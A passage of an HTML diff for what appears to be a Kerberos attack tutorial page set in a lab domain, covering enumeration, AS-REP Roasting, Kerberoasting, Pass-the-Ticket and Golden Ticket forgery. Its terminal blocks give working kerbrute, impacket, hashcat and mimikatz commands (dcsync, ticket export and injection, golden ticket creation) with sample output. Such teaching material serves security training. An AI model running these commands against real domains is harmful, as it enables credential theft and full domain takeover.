+        <div style="background:rgba(255,255,255,0.04);border:1px solid var(--border);border-radius:8px;padding:12px"><div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--dim);margin-bottom:4px">IF STOLEN</div><div style="font-size:12px;color:var(--red)">Golden Ticket possible</div></div>
+        <div style="background:rgba(255,255,255,0.04);border:1px solid var(--border);border-radius:8px;padding:12px"><div style="font-family:'JetBrains Mono',monospace;font-size:10px;color:var(--dim);margin-bottom:4px">IMPACT</div><div style="font-size:12px;color:var(--red)">Full domain compromise</div></div>
+      </div>
+    </div>
+    <div>
+      <div class="step-flow">
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(6,182,212,0.12);border:2px solid var(--cyan);color:var(--cyan)">1</div>
+          <div class="step-body"><div class="step-title">Normal Operation</div><div class="step-desc">Every TGT issued to every user in the domain is encrypted and signed using the KRBTGT account's password hash. This is how the KDC maintains trust.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">2</div>
+          <div class="step-body"><div class="step-title">Attacker Compromises DC</div><div class="step-desc">Attacker gains Domain Admin on DC01. Uses secretsdump.py to extract the KRBTGT NTLM hash from the domain database.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(239,68,68,0.15);border:2px solid var(--red);color:var(--red)">3</div>
+          <div class="step-body"><div class="step-title">Forge Unlimited TGTs</div><div class="step-desc">With the KRBTGT hash, the attacker can create a TGT for <em>any user</em>, including Administrator. The ticket looks legitimate to every service in the domain.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(239,68,68,0.2);border:2px solid var(--red);color:var(--red)">4</div>
+          <div class="step-body"><div class="step-title">Persistent Access</div><div class="step-desc">Even if all passwords are reset, the attacker still has access. Only rotating the KRBTGT password twice invalidates existing Golden Tickets.</div></div>
+        </div>
+      </div>
+      <div class="important-msg red mt-24">
+        <div class="important-msg-icon">💀</div>
+        <div class="important-msg-text">"KRBTGT hash = master key to the entire domain."</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 7: ATTACK CHAIN OVERVIEW ░░░░░ -->
+<section class="section fade-in" id="chain-overview">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 07</div>
+    <h2 class="section-title">Attack Chain Overview</h2>
+    <p class="section-desc">Kerberos attacks follow a natural progression. Each phase builds on the previous, escalating from initial reconnaissance to full domain dominance. Click each stage to explore.</p>
+  </div>
+
+  <div class="timeline">
+    <div class="timeline-stages">
+      <div class="timeline-stage active" onclick="showStage(0,this)">
+        <div class="timeline-stage-name" style="color:var(--green)">Enumeration</div>
+        <div class="timeline-stage-sub">Recon Phase</div>
+      </div>
+      <div class="timeline-stage" onclick="showStage(1,this)">
+        <div class="timeline-stage-name" style="color:var(--cyan)">Credential Attacks</div>
+        <div class="timeline-stage-sub">Hash Capture</div>
+      </div>
+      <div class="timeline-stage" onclick="showStage(2,this)">
+        <div class="timeline-stage-name" style="color:var(--amber)">Ticket Theft</div>
+        <div class="timeline-stage-sub">LSASS & PtT</div>
+      </div>
+      <div class="timeline-stage" onclick="showStage(3,this)">
+        <div class="timeline-stage-name" style="color:var(--purple)">Ticket Forgery</div>
+        <div class="timeline-stage-sub">Golden / Silver</div>
+      </div>
+      <div class="timeline-stage" onclick="showStage(4,this)">
+        <div class="timeline-stage-name" style="color:var(--red)">Persistence</div>
+        <div class="timeline-stage-sub">Long-term access</div>
+      </div>
+      <div class="timeline-stage" onclick="showStage(5,this)">
+        <div class="timeline-stage-name" style="color:var(--red)">Domain Dominance</div>
+        <div class="timeline-stage-sub">Full compromise</div>
+      </div>
+    </div>
+    <div class="timeline-detail visible" id="stage-detail">
+      <div>
+        <h3 class="card-title" style="color:var(--green)" id="stage-title">🔍 Phase 1: Enumeration</h3>
+        <p class="card-text" id="stage-desc">Before any attack can happen, the attacker must map the environment. This includes discovering valid usernames, finding accounts with SPNs, identifying users with pre-authentication disabled, and locating domain controllers.</p>
+        <div class="mt-16" id="stage-tools"></div>
+      </div>
+      <div id="stage-attacks">
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--dim);margin-bottom:12px;text-transform:uppercase">TECHNIQUES</div>
+        <div class="card"><div style="color:var(--green);font-family:'Sora',sans-serif;font-weight:700;font-size:13px">kerbrute userenum</div><div class="card-text mt-8">Username discovery via Kerberos pre-auth errors — stealthy, no failed login events</div></div>
+        <div class="card mt-8"><div style="color:var(--green);font-family:'Sora',sans-serif;font-weight:700;font-size:13px">GetUserSPNs.py</div><div class="card-text mt-8">Enumerate all SPN accounts — finds Kerberoasting targets</div></div>
+        <div class="card mt-8"><div style="color:var(--green);font-family:'Sora',sans-serif;font-weight:700;font-size:13px">GetNPUsers.py</div><div class="card-text mt-8">Find users without pre-authentication — AS-REP Roasting targets</div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 8: ENUMERATION ░░░░░ -->
+<section class="section fade-in" id="enum">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 08</div>
+    <h2 class="section-title">Kerberos Enumeration</h2>
+    <p class="section-desc">Reconnaissance precedes every attack. Attackers enumerate users, SPNs, pre-auth settings, and domain controllers before choosing which attack to launch.</p>
+  </div>
+
+  <div class="grid-2" style="margin-bottom:32px">
+    <div>
+      <div class="card-title" style="margin-bottom:16px">Enumeration Targets</div>
+      <div class="step-flow">
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(16,185,129,0.12);border:2px solid var(--green);color:var(--green);font-size:11px">USER</div>
+          <div class="step-body"><div class="step-title">Username Discovery</div><div class="step-desc">Valid domain usernames needed for AS-REP Roasting, password spraying, and targeted attacks. Tools: kerbrute, rpcclient, ldapsearch</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(245,158,11,0.12);border:2px solid var(--amber);color:var(--amber);font-size:11px">SPN</div>
+          <div class="step-body"><div class="step-title">SPN Enumeration</div><div class="step-desc">Accounts with SPNs are Kerberoasting targets. Any domain user can enumerate SPNs — no special privileges needed. Tools: GetUserSPNs.py</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(6,182,212,0.12);border:2px solid var(--cyan);color:var(--cyan);font-size:11px">PRE</div>
+          <div class="step-body"><div class="step-title">Pre-Auth Settings</div><div class="step-desc">Users with pre-authentication disabled can be AS-REP Roasted. GetNPUsers.py identifies these accounts automatically.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(139,92,246,0.12);border:2px solid var(--purple);color:var(--purple);font-size:11px">DC</div>
+          <div class="step-body"><div class="step-title">Domain Controller</div><div class="step-desc">The KDC processes all Kerberos requests. Must be identified before any attack. Tools: nslookup, ldapsearch, CrackMapExec</div></div>
+        </div>
+      </div>
+    </div>
+    <div>
+      <div class="tools-grid" style="grid-template-columns:1fr 1fr">
+        <div class="tool-card"><div class="tool-card-icon">🔧</div><div class="tool-card-name">kerbrute</div><div class="tool-card-purpose">Username enumeration, password spraying via Kerberos</div></div>
+        <div class="tool-card"><div class="tool-card-icon">🐍</div><div class="tool-card-name">GetUserSPNs.py</div><div class="tool-card-purpose">SPN enumeration, Kerberoasting prep</div></div>
+        <div class="tool-card"><div class="tool-card-icon">🔍</div><div class="tool-card-name">ldapsearch</div><div class="tool-card-purpose">LDAP queries for users, groups, domain info</div></div>
+        <div class="tool-card"><div class="tool-card-icon">📡</div><div class="tool-card-name">rpcclient</div><div class="tool-card-purpose">User/group enum via RPC, RID cycling</div></div>
+        <div class="tool-card"><div class="tool-card-icon">🗺️</div><div class="tool-card-name">CrackMapExec</div><div class="tool-card-purpose">AD enum framework, SMB, LDAP, Kerberos</div></div>
+        <div class="tool-card"><div class="tool-card-icon">👻</div><div class="tool-card-name">GetNPUsers.py</div><div class="tool-card-purpose">AS-REP target discovery, pre-auth check</div></div>
+      </div>
+    </div>
+  </div>
+
+  <div class="terminal">
+    <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">kali@attacker ~ — Kerberos Enumeration</span><span class="terminal-copy" onclick="copyTerminal(this)">📋 Copy</span></div>
+    <div class="terminal-body">
+      <span class="t-comment"># Step 1: Enumerate valid usernames</span><br>
+      <span class="t-prompt">$</span> <span class="t-cmd">kerbrute userenum</span> <span class="t-flag">--dc</span> <span class="t-arg">172.16.0.10</span> <span class="t-flag">-d</span> <span class="t-arg">hackverse.local</span> <span class="t-arg">users.txt</span><br>
+      <span class="t-output">[+] VALID USERNAME: administrator@hackverse.local<br>[+] VALID USERNAME: <span class="t-highlight">employee1@hackverse.local</span><br>[+] VALID USERNAME: <span class="t-highlight">sqlservice@hackverse.local</span></span><br><br>
+      <span class="t-comment"># Step 2: Find SPN accounts (Kerberoasting targets)</span><br>
+      <span class="t-prompt">$</span> <span class="t-cmd">GetUserSPNs.py</span> <span class="t-arg">hackverse.local/employee1:Password123</span> <span class="t-flag">-dc-ip</span> <span class="t-arg">172.16.0.10</span><br>
+      <span class="t-output">ServicePrincipalName                  Name        MemberOf<br>MSSQLSvc/sql01.hackverse.local:1433   <span class="t-highlight">sqlservice</span>  Domain Admins<br>HTTP/web01.hackverse.local            <span class="t-highlight">webappsvc</span>   IIS_Admins</span><br><br>
+      <span class="t-comment"># Step 3: Find users without pre-auth (AS-REP Roasting targets)</span><br>
+      <span class="t-prompt">$</span> <span class="t-cmd">GetNPUsers.py</span> <span class="t-arg">hackverse.local/</span> <span class="t-flag">-usersfile</span> <span class="t-arg">users.txt</span> <span class="t-flag">-dc-ip</span> <span class="t-arg">172.16.0.10</span><br>
+      <span class="t-output"><span class="t-success">$krb5asrep$23$employee1@HACKVERSE.LOCAL:...</span><br>[+] Pre-auth disabled! Hash captured for: employee1</span>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 9: AS-REP ROASTING ░░░░░ -->
+<section class="section fade-in" id="asrep">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 09 — Authentication Phase Attack</div>
+    <h2 class="section-title">AS-REP Roasting</h2>
+    <p class="section-desc">Targets user accounts with Kerberos pre-authentication disabled. The Domain Controller responds to unauthenticated requests — returning encrypted data that can be cracked offline.</p>
+  </div>
+
+  <div class="important-msg mt-16 mb-32" style="margin-bottom:32px">
+    <div class="important-msg-icon">⚡</div>
+    <div class="important-msg-text">"No authentication required." — The KDC skips identity verification and sends back crackable encrypted data.</div>
+  </div>
+
+  <div class="proto-flow" style="margin-bottom:32px">
+    <div class="proto-actor attacker">
+      <span class="proto-actor-icon">🕵️</span>
+      <div class="proto-actor-name">Attacker Machine</div>
+      <div class="proto-actor-sub">Kali Linux / impacket</div>
+      <div style="margin-top:12px;font-size:11px;color:var(--dim);font-family:'JetBrains Mono',monospace">GetNPUsers.py</div>
+    </div>
+    <div class="proto-messages">
+      <div class="proto-msg right">
+        <span class="proto-msg-label">AS-REQ (no pre-auth)</span>
+        <div class="proto-msg-line"></div>
+      </div>
+      <div class="proto-note">Attacker sends unauthenticated request for employee1</div>
+      <div class="proto-msg left">
+        <div class="proto-msg-line"></div>
+        <span class="proto-msg-label">AS-REP (encrypted data)</span>
+      </div>
+      <div class="proto-note">DC responds without verifying identity — returns encrypted hash</div>
+      <div class="proto-msg amber">
+        <span class="proto-msg-label">🔓 Offline Crack</span>
+        <div class="proto-msg-line" style="background:linear-gradient(90deg,var(--amber),transparent)"></div>
+      </div>
+      <div class="proto-note">hashcat cracks the $krb5asrep hash → password recovered</div>
+    </div>
+    <div class="proto-actor dc">
+      <span class="proto-actor-icon">🖥️</span>
+      <div class="proto-actor-name">Domain Controller</div>
+      <div class="proto-actor-sub">DC01.hackverse.local (KDC)</div>
+      <div style="margin-top:12px">
+        <div style="background:rgba(245,158,11,0.15);border:1px solid rgba(245,158,11,0.3);border-radius:6px;padding:8px;font-size:11px;color:var(--amber);font-family:'JetBrains Mono',monospace">⚠ Pre-Auth<br>DISABLED for<br>employee1</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="grid-2">
+    <div>
+      <div class="card-title" style="margin-bottom:16px">Attack Workflow</div>
+      <div class="step-flow">
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(6,182,212,0.12);border:2px solid var(--cyan);color:var(--cyan)">1</div>
+          <div class="step-body"><div class="step-title">Identify Vulnerable Accounts</div><div class="step-desc">Use GetNPUsers.py to find accounts with "Do not require Kerberos preauthentication" set in AD.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(16,185,129,0.12);border:2px solid var(--green);color:var(--green)">2</div>
+          <div class="step-body"><div class="step-title">Send Unauthenticated AS-REQ</div><div class="step-desc">No credentials needed. Attacker sends an AS-REQ for the target username without any authentication proof.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(245,158,11,0.12);border:2px solid var(--amber);color:var(--amber)">3</div>
+          <div class="step-body"><div class="step-title">KDC Returns AS-REP</div><div class="step-desc">Domain Controller responds immediately with an AS-REP containing data encrypted with the user's password hash.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">4</div>
+          <div class="step-body"><div class="step-title">Crack Offline with Hashcat</div><div class="step-desc">The $krb5asrep hash is cracked offline. No account lockout risk. Password is recovered if weak.</div></div>
+        </div>
+      </div>
+    </div>
+    <div>
+      <div class="terminal">
+        <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">AS-REP Roasting Demo</span></div>
+        <div class="terminal-body">
+          <span class="t-comment"># Request AS-REP hashes (no creds needed)</span><br>
+          <span class="t-prompt">$</span> <span class="t-cmd">GetNPUsers.py hackverse.local/</span> <span class="t-flag">-usersfile</span> <span class="t-arg">users.txt</span> <span class="t-flag">-dc-ip</span> <span class="t-arg">172.16.0.10</span> <span class="t-flag">-format</span> <span class="t-arg">hashcat</span><br><br>
+          <span class="t-output"><span class="t-success">$krb5asrep$23$employee1@HACKVERSE.LOCAL:</span><br><span class="t-highlight">a4b2c8d9e3f1...</span><span class="t-dim">...truncated</span></span><br><br>
+          <span class="t-comment"># Crack with hashcat (mode 18200)</span><br>
+          <span class="t-prompt">$</span> <span class="t-cmd">hashcat</span> <span class="t-flag">-m</span> <span class="t-arg">18200</span> <span class="t-arg">hash.txt</span> <span class="t-arg">rockyou.txt</span><br><br>
+          <span class="t-output"><span class="t-success">$krb5asrep$23$employee1...:Password123</span><br>[+] Cracked! employee1 password: <span class="t-highlight">Password123</span></span>
+        </div>
+      </div>
+      <div class="card mt-16">
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--green);margin-bottom:8px">ATTACK ADVANTAGES</div>
+        <div style="font-size:13px;color:var(--muted);line-height:2">✦ No authentication required<br>✦ No account lockout risk<br>✦ Offline cracking — no network noise<br>✦ Works from unauthenticated position</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 10: KERBEROASTING ░░░░░ -->
+<section class="section fade-in" id="kerberoasting">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 10 — TGS Phase Attack</div>
+    <h2 class="section-title">Kerberoasting</h2>
+    <p class="section-desc">Abuses the Kerberos TGS phase to extract service ticket hashes for offline cracking. Any authenticated domain user can perform this attack — no admin privileges needed.</p>
+  </div>
+
+  <div class="important-msg">
+    <div class="important-msg-icon">🔑</div>
+    <div class="important-msg-text">"Service tickets are encrypted using service account passwords. Request the ticket, extract the hash, crack it offline."</div>
+  </div>
+
+  <div class="proto-flow mt-32" style="margin-top:32px;margin-bottom:32px">
+    <div class="proto-actor attacker">
+      <span class="proto-actor-icon">🕵️</span>
+      <div class="proto-actor-name">Attacker</div>
+      <div class="proto-actor-sub">Valid domain user</div>
+      <div style="margin-top:8px;font-size:10px;font-family:'JetBrains Mono',monospace;color:var(--dim)">employee1:Password123</div>
+    </div>
+    <div class="proto-messages">
+      <div class="proto-msg right">
+        <span class="proto-msg-label">TGS-REQ (SPN enumeration)</span>
+        <div class="proto-msg-line"></div>
+      </div>
+      <div class="proto-note">Step 1–2: Auth as domain user, then enumerate SPNs</div>
+      <div class="proto-msg right">
+        <span class="proto-msg-label">TGS-REQ for sqlservice SPN</span>
+        <div class="proto-msg-line"></div>
+      </div>
+      <div class="proto-note">Step 3: Request service ticket for MSSQLSvc/sql01</div>
+      <div class="proto-msg left">
+        <div class="proto-msg-line"></div>
+        <span class="proto-msg-label">TGS-REP (encrypted ticket)</span>
+      </div>
+      <div class="proto-note">DC returns ticket encrypted with sqlservice password hash</div>
+      <div class="proto-msg amber">
+        <span class="proto-msg-label">🔓 Offline Crack</span>
+        <div class="proto-msg-line" style="background:linear-gradient(90deg,var(--amber),transparent)"></div>
+      </div>
+    </div>
+    <div class="proto-actor target">
+      <span class="proto-actor-icon">🖥️</span>
+      <div class="proto-actor-name">KDC / TGS</div>
+      <div class="proto-actor-sub">DC01.hackverse.local</div>
+      <div style="margin-top:12px">
+        <div style="background:rgba(245,158,11,0.1);border:1px solid rgba(245,158,11,0.25);border-radius:6px;padding:8px;font-size:10px;color:var(--amber);font-family:'JetBrains Mono',monospace">Encrypted with<br>sqlservice<br>password hash</div>
+      </div>
+    </div>
+  </div>
+
+  <div class="terminal">
+    <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">Kerberoasting — GetUserSPNs.py</span><span class="terminal-copy" onclick="copyTerminal(this)">📋 Copy</span></div>
+    <div class="terminal-body">
+      <span class="t-comment"># Request all service tickets (as authenticated domain user)</span><br>
+      <span class="t-prompt">$</span> <span class="t-cmd">GetUserSPNs.py</span> <span class="t-arg">hackverse.local/employee1:Password123</span> <span class="t-flag">-dc-ip</span> <span class="t-arg">172.16.0.10</span> <span class="t-flag">-request</span><br><br>
+      <span class="t-output">ServicePrincipalName                  Name       Hash<br>MSSQLSvc/sql01.hackverse.local:1433   sqlservice <span class="t-success">$krb5tgs$23$*sqlservice*...</span><br><br></span>
+      <span class="t-comment"># Crack with hashcat (mode 13100)</span><br>
+      <span class="t-prompt">$</span> <span class="t-cmd">hashcat</span> <span class="t-flag">-m</span> <span class="t-arg">13100</span> <span class="t-arg">tgs.hash</span> <span class="t-arg">rockyou.txt</span><br>
+      <span class="t-output"><span class="t-success">$krb5tgs$23$*sqlservice*...:Sql@dmin2023!</span><br>[+] Cracked! sqlservice password: <span class="t-highlight">Sql@dmin2023!</span></span>
+    </div>
+  </div>
+
+  <div class="grid-2 mt-32" style="margin-top:32px">
+    <div class="card">
+      <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--amber);margin-bottom:12px">WHY IT WORKS</div>
+      <p class="card-text">Kerberos encrypts service tickets using the service account's NTLM hash. This is a protocol design behavior — not a bug. The encrypted ticket acts as an offline oracle: if you can crack it, you recover the password. Service accounts with weak or old passwords are highly vulnerable.</p>
+    </div>
+    <div class="card">
+      <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--green);margin-bottom:12px">COMPARISON: AS-REP vs KERBEROASTING</div>
+      <div style="display:grid;grid-template-columns:1fr 1fr;gap:10px">
+        <div><div style="font-size:11px;color:var(--cyan);font-family:'JetBrains Mono',monospace;margin-bottom:6px">AS-REP Roasting</div><div style="font-size:12px;color:var(--muted)">Target: Users without pre-auth<br>Creds needed: None<br>Phase: AS-REQ/AS-REP</div></div>
+        <div><div style="font-size:11px;color:var(--amber);font-family:'JetBrains Mono',monospace;margin-bottom:6px">Kerberoasting</div><div style="font-size:12px;color:var(--muted)">Target: Service accounts (SPN)<br>Creds needed: Valid domain user<br>Phase: TGS-REQ/TGS-REP</div></div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 11: PASS-THE-TICKET ░░░░░ -->
+<section class="section fade-in" id="ptt">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 11 — Ticket Cache Attack</div>
+    <h2 class="section-title">Pass-the-Ticket</h2>
+    <p class="section-desc">Steal valid Kerberos tickets from LSASS memory and inject them into your own session. No password needed — the service trusts the ticket and grants access.</p>
+  </div>
+
+  <div class="important-msg green">
+    <div class="important-msg-icon">🎟️</div>
+    <div class="important-msg-text">"No password required. Inject the ticket — authenticate as the victim."</div>
+  </div>
+
+  <div class="grid-2 mt-32" style="margin-top:32px">
+    <div class="step-flow">
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">1</div>
+        <div class="step-body"><div class="step-title">Compromise HR-PC01</div><div class="step-desc">Attacker gains access to an endpoint in hackverse.local. The logged-in user is employee1 (who happens to be a Domain Admin).</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">2</div>
+        <div class="step-body"><div class="step-title">Access LSASS Memory</div><div class="step-desc">Using Mimikatz or Rubeus, attacker reads the LSASS process memory where Kerberos tickets are cached.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(245,158,11,0.12);border:2px solid var(--amber);color:var(--amber)">3</div>
+        <div class="step-body"><div class="step-title">Extract TGT / Service Tickets</div><div class="step-desc">Tickets are exported as .kirbi files. The administrator TGT is the jackpot — it can be used to access any resource in the domain.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(16,185,129,0.12);border:2px solid var(--green);color:var(--green)">4</div>
+        <div class="step-body"><div class="step-title">Inject Ticket on Attacker Machine</div><div class="step-desc">Using kerberos::ptt in Mimikatz or Rubeus ptt, the stolen ticket is injected into the attacker's current session.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(16,185,129,0.15);border:2px solid var(--green);color:var(--green)">5</div>
+        <div class="step-body"><div class="step-title">Lateral Movement</div><div class="step-desc">Attacker can now access DC01, SQL01, FS01 as the ticket owner. Services trust the Kerberos ticket — authentication succeeds.</div></div>
+      </div>
+    </div>
+    <div>
+      <div class="terminal">
+        <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">Pass-the-Ticket — Mimikatz</span></div>
+        <div class="terminal-body">
+          <span class="t-comment"># List available tickets in LSASS</span><br>
+          <span class="t-prompt">mimikatz #</span> <span class="t-cmd">sekurlsa::tickets</span><br><br>
+          <span class="t-output">Session 0 ; AuthId: 0;12345<br>  UserName: <span class="t-highlight">administrator</span><br>  Domain  : HACKVERSE<br>  [TGT] hackverse.local → administrator<br>  [TGS] MSSQLSvc/sql01.hackverse.local</span><br><br>
+          <span class="t-comment"># Export all tickets to .kirbi files</span><br>
+          <span class="t-prompt">mimikatz #</span> <span class="t-cmd">sekurlsa::tickets /export</span><br><br>
+          <span class="t-comment"># Inject stolen ticket into current session</span><br>
+          <span class="t-prompt">mimikatz #</span> <span class="t-cmd">kerberos::ptt</span> <span class="t-arg">[0;12345]-2-0-40810000-administrator@hackverse.local.kirbi</span><br><br>
+          <span class="t-output"><span class="t-success">* File: OK — Ticket injected successfully</span><br>[+] Now authenticating as: administrator@HACKVERSE.LOCAL</span>
+        </div>
+      </div>
+      <div class="card mt-16">
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--purple);margin-bottom:8px">ENVIRONMENT: hackverse.local</div>
+        <div style="display:grid;grid-template-columns:1fr 1fr;gap:12px;font-size:12px;color:var(--muted)">
+          <div>✦ DC01 — Domain Controller<br>✦ SQL01 — Database server<br>✦ FS01 — File server</div>
+          <div>✦ HR-PC01 — Compromised host<br>✦ WEB01 — Web server<br>✦ employee1 — Ticket owner</div>
+        </div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 12: GOLDEN TICKET ░░░░░ -->
+<section class="section fade-in" id="golden" style="border-left:3px solid var(--red)">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 12 — CRITICAL: Ticket Forgery</div>
+    <h2 class="section-title" style="color:var(--red)">Golden Ticket Attack</h2>
+    <p class="section-desc">The most devastating attack in Active Directory. By forging a Ticket Granting Ticket using the KRBTGT hash, an attacker can impersonate any user, bypass the KDC, and maintain persistent domain access indefinitely.</p>
+  </div>
+
+  <div style="background:rgba(239,68,68,0.06);border:1px solid rgba(239,68,68,0.2);border-radius:12px;padding:24px;margin-bottom:32px;display:flex;align-items:center;gap:20px">
+    <div style="font-size:42px">👑</div>
+    <div>
+      <div style="font-family:'Sora',sans-serif;font-weight:800;font-size:18px;color:var(--red)">KRBTGT hash = Master Key = Domain Compromise</div>
+      <div style="font-size:14px;color:var(--muted);margin-top:4px">With this hash, the attacker becomes the KDC. They forge any ticket, for any user, for any service — with no expiry and no detection.</div>
+    </div>
+  </div>
+
+  <div class="grid-2">
+    <div class="step-flow">
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">1</div>
+        <div class="step-body"><div class="step-title">Compromise Domain Controller</div><div class="step-desc">Attacker gains Domain Admin access to DC01.hackverse.local. Required before extracting KRBTGT hash.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.12);border:2px solid var(--red);color:var(--red)">2</div>
+        <div class="step-body"><div class="step-title">Extract KRBTGT Hash</div><div class="step-desc">Using secretsdump.py or Mimikatz lsadump::dcsync, extract the KRBTGT account's NTLM hash from the domain database.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.15);border:2px solid var(--red);color:var(--red)">3</div>
+        <div class="step-body"><div class="step-title">Forge a TGT</div><div class="step-desc">Using Rubeus or Mimikatz kerberos::golden with the KRBTGT hash, create a fake TGT claiming to be "Administrator" with Domain Admin privileges.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.2);border:2px solid var(--red);color:var(--red)">4</div>
+        <div class="step-body"><div class="step-title">Inject & Access Everything</div><div class="step-desc">Inject the forged TGT. The domain controller validates it (it appears signed by KRBTGT). Access any service in the domain as any user.</div></div>
+      </div>
+      <div class="step-item">
+        <div class="step-num" style="background:rgba(239,68,68,0.25);border:2px solid var(--red);color:var(--red)">5</div>
+        <div class="step-body"><div class="step-title">Persistent Backdoor</div><div class="step-desc">Unless KRBTGT password is rotated twice, attacker maintains access even after incident response. Passwords can change — the Golden Ticket persists.</div></div>
+      </div>
+    </div>
+    <div>
+      <div class="terminal">
+        <div class="terminal-bar"><div class="terminal-dots"><div class="terminal-dot"></div><div class="terminal-dot"></div><div class="terminal-dot"></div></div><span class="terminal-title">Golden Ticket — Mimikatz</span></div>
+        <div class="terminal-body">
+          <span class="t-comment"># Step 1: Extract KRBTGT hash via DCSync</span><br>
+          <span class="t-prompt">mimikatz #</span> <span class="t-cmd">lsadump::dcsync</span> <span class="t-flag">/user:</span><span class="t-arg">krbtgt</span><br>
+          <span class="t-output">Object RDN : krbtgt<br><br>Credentials:<br>  Hash NTLM: <span class="t-highlight">1a2b3c4d5e6f789abc...</span></span><br><br>
+          <span class="t-comment"># Step 2: Get domain SID</span><br>
+          <span class="t-prompt">$</span> <span class="t-cmd">whoami /user</span><br>
+          <span class="t-output">HACKVERSE\employee1  SID: <span class="t-highlight">S-1-5-21-3847...-500</span></span><br><br>
+          <span class="t-comment"># Step 3: Generate Golden Ticket</span><br>
+          <span class="t-prompt">mimikatz #</span> <span class="t-cmd">kerberos::golden</span> <span class="t-flag">/user:</span><span class="t-arg">Administrator</span> <span class="t-flag">/domain:</span><span class="t-arg">hackverse.local</span> <span class="t-flag">/sid:</span><span class="t-arg">S-1-5-21-3847...</span> <span class="t-flag">/krbtgt:</span><span class="t-arg">1a2b3c4d...</span><br><br>
+          <span class="t-output"><span class="t-success">Golden ticket for 'Administrator @ hackverse.local' successfully submitted</span><br>[+] TGT forged — domain fully compromised</span>
+        </div>
+      </div>
+      <div style="background:rgba(239,68,68,0.06);border:1px solid rgba(239,68,68,0.2);border-radius:10px;padding:16px;margin-top:16px">
+        <div style="font-family:'JetBrains Mono',monospace;font-size:11px;color:var(--red);margin-bottom:8px">⚠ IMPACT SUMMARY</div>
+        <div style="font-size:13px;color:var(--muted);line-height:2">✦ Impersonate any domain user<br>✦ Access any service in domain<br>✦ Bypass KDC validation<br>✦ Persist after password resets<br>✦ Unlimited ticket validity</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- ░░░░░ SECTION 13: SILVER TICKET ░░░░░ -->
+<section class="section fade-in" id="silver">
+  <div class="section-header">
+    <div class="section-eyebrow">Section 13 — Stealth Ticket Forgery</div>
+    <h2 class="section-title">Silver Ticket Attack</h2>
+    <p class="section-desc">Forge service tickets directly — no Domain Controller interaction. Stealthier than Golden Ticket, targeted at specific services. Ideal for maintaining access without triggering DC-level logs.</p>
+  </div>
+
+  <div class="important-msg purple">
+    <div class="important-msg-icon">🌑</div>
+    <div class="important-msg-text">"No Domain Controller interaction. The forged service ticket goes directly to the service — bypassing DC logging entirely."</div>
+  </div>
+
+  <div class="grid-2 mt-32" style="margin-top:32px">
+    <div>
+      <div class="step-flow">
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(139,92,246,0.12);border:2px solid var(--purple);color:var(--purple)">1</div>
+          <div class="step-body"><div class="step-title">Obtain Service Account Hash</div><div class="step-desc">Attacker compromises the service account (e.g., sqlservice) or extracts its NTLM hash from a compromised machine. No DC needed.</div></div>
+        </div>
+        <div class="step-item">
+          <div class="step-num" style="background:rgba(139,92,246,0.12);border:2px solid var(--purple);color:var(--purple)">2</div>
